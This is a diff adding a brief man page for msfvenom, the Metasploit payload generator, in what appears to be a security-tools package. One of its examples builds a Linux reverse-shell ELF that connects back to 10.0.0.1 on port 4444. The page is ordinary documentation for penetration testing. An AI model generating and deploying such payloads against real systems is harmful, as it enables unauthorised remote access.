@@ -1,0 +1,28 @@
+.TH "MSFVENOM" 1 "2026-12-03" "Alpine Security Tools" "User Commands"
+.SH NAME
+msfvenom \- Metasploit standalone payload generator and encoder
+.SH SYNOPSIS
+.B msfvenom \-p PAYLOAD [OPTIONS]
+.SH DESCRIPTION
+Msfvenom generates and encodes shellcode and standalone executables across architectures and formats (ELF, PE, raw, Python, PowerShell, WAR, etc.).
+.PP
+Installed via: Metasploit Framework (/opt/sectools/metasploit\-framework, wrapper /usr/local/bin/msfvenom).
+Run \fBmsfvenom \-\-help\fR (or \fBmsfvenom \-h\fR) for the complete list of flags and subcommands.
+.SH EXAMPLES
+.PP
+.RS
+.EX
+msfvenom -l payloads
+.EE
+.RE
+.PP
+.RS
+.EX
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell.elf
+.EE
+.RE
+.SH FILES
+.TP
+.I /opt/sectools/metasploit\-framework
+.SH SEE ALSO
+.BR sectools (7)
